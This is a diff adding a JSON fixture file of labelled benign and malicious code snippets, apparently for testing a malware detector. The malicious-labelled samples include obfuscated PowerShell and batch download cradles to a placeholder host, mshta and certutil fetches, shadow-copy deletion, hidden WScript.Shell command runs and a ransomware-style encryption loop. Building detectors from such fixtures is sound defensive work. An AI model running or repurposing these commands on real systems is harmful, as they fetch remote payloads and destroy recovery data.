@@ -1,0 +1,43 @@
+{
+  "py_samples": {
+    "unlinked_benign": "import os\ndef list_logs():\n    return list(os.walk('logs'))\ndef remove_temp():\n    if os.path.exists('tmp.lock'):\n        os.remove('tmp.lock')\n",
+    "loop_helper_crypto": "import os\nfrom cryptography.fernet import Fernet\ndef encrypt_one(p, f):\n    f.encrypt(b'data')\ndef main():\n    f = Fernet(b'A'*44)\n    for r, _, fs in os.walk('C:/fake_dir'):\n        for name in fs:\n            encrypt_one(name, f)\n",
+    "folded_getattr_inject": "import ctypes\nfn_name = 'Virtual' + 'Alloc'\nptr = getattr(ctypes.windll.kernel32, fn_name)\n",
+    "broken_py": "def incomplete(:\n    return 1\n",
+    "cache_clean": "print('clean_123456')\n# padding bytes here 00000\n",
+    "cache_evil": "import os;os.system('powershell -enc UwB0AGE=')\n"
+  },
+  "wsh_batch_samples": {
+    "benign_vbs": "' sh.Run \"cmd.exe /c calc\", 0\nREM sh.SendKeys \"dir{ENTER}\"\nMsgBox \"SendKeys AppActivate DownloadString\", 64, \"Doc\"\nSet sh = CreateObject(\"WScript.Shell\")\nsh.AppActivate \"Notepad\"\nsh.Run \"calc.exe\"\n",
+    "obf_vbs": "Set s = CreateObject(\"WS\" & \"cript.Sh\" & \"ell\")\ns.Run \"cm\" & \"d.exe /c whoami\", 0, False\n",
+    "vbe_stream": "#@~^AAAAAA==sample_opaque_encoded_block==^#~@\n",
+    "bat_obf": "@echo off\nREM Benign comment mentioning certutil -decode\nset TOOL=ms^hta\n%TOOL% http://example.invalid/payload.hta\n",
+    "bat_dyn": "@echo off\n%UnknownDynRunner% --status\n"
+  },
+  "comparison_fixtures": [
+    ["ben_ps_comment_cradle.ps1", 0, "<#\nIEX (New-Object Net.WebClient).DownloadString('https://example.invalid/x')\n#>\nGet-Date\n"],
+    ["ben_ps_cursor_read.ps1", 0, "$p = [System.Windows.Forms.Cursor]::Position\nWrite-Output $p.X\n"],
+    ["ben_ps_bitmap_resize.ps1", 0, "$b = [System.Drawing.Bitmap]::new(64, 64)\n$b.Dispose()\n"],
+    ["ben_ps_profile_check.ps1", 0, "if (Test-Path $PROFILE) { Write-Output 'Found' }\n"],
+    ["ben_ps_appactivate.ps1", 0, "$s = New-Object -ComObject WScript.Shell\n$s.AppActivate('Notepad') | Out-Null\n"],
+    ["ben_ps_copy_loop.ps1", 0, "for ($i=1;$i-le 5;$i++) { Copy-Item a.txt a.txt.locked }\n"],
+    ["ben_py_unlinked_funcs.py", 0, "import os\ndef a(): return list(os.walk('.'))\ndef b(): os.remove('tmp.txt')\n"],
+    ["ben_py_doc_lolbin.py", 0, "EXAMPLES = ['powershell -w hidden -enc UwB0AGEA', 'vssadmin delete shadows']\nprint(len(EXAMPLES))\n"],
+    ["ben_vbs_comment_hidden.vbs", 0, "' sh.Run \"cmd.exe /c dir\", 0\nSet sh = CreateObject(\"WScript.Shell\")\nsh.Run \"calc.exe\"\n"],
+    ["ben_vbs_msgbox_sendkeys.vbs", 0, "MsgBox \"Example: SendKeys and AppActivate\", 64, \"Help\"\n"],
+    ["ben_bat_rem_certutil.bat", 0, "@echo off\nREM certutil -urlcache -f http://example.invalid/a.exe\necho clean build\n"],
+    ["ben_py_simple_math.py", 0, "vals = [x * x for x in range(10)]\nprint(sum(vals))\n"],
+    ["mal_ps_concat_cradle.ps1", 1, "$x='I'+'EX'; $w=New-Object Net.WebClient; & $x ($w.('Download'+'String')('https://example.invalid/a'))\n"],
+    ["mal_ps_backtick_iex.ps1", 1, "$w = New-Object Net.WebClient\nI`E`X ($w.Down`loadSt`ring('https://example.invalid/b'))\n"],
+    ["mal_ps_type_space_aes.ps1", 1, "$a = New-Object ([ System . Security . Cryptography . AesManaged ])\nforeach ($x in (Get-ChildItem C:\\dummy -Recurse)) { $a.CreateEncryptor() }\n"],
+    ["mal_ps_cursor_write.ps1", 1, "[System.Windows.Forms.Cursor]::Position = [System.Drawing.Point]::new(10, 10)\n"],
+    ["mal_ps_camera_uri.ps1", 1, "Start-Process 'microsoft.windows.camera:'\n"],
+    ["mal_py_getattr_inject.py", 1, "import ctypes\nk = 'Virtual' + 'Alloc'\nfn = getattr(ctypes.windll.kernel32, k)\n"],
+    ["mal_py_loop_encrypt.py", 1, "import os\nfrom cryptography.fernet import Fernet\nf = Fernet(b'A'*44)\nfor r, _, fs in os.walk('C:/dummy'): f.encrypt(b'1')\n"],
+    ["mal_py_obf_exec_eval.py", 1, "import base64\nc = base64.b64decode('cHJpbnQoMSk=')\nexec(c)\n"],
+    ["mal_vbs_chr_hidden.vbs", 1, "Set s = CreateObject(\"WS\" & \"cript.Shell\")\ns.Run Chr(99)&Chr(109)&Chr(100) & \" /c whoami\", 0, False\n"],
+    ["mal_hta_script_sendkeys.hta", 1, "<html><script>Set s=CreateObject(\"WScript.Shell\"): s.SendKeys \"dir{ENTER}\"</script></html>\n"],
+    ["mal_bat_caret_var.bat", 1, "@echo off\nset X=cer^tutil\n%X% -urlcache -split -f http://example.invalid/a.exe out.exe\n"],
+    ["mal_bat_vss_wipe.bat", 1, "@echo off\nvssadmin delete shadows /all /quiet\n"]
+  ]
+}
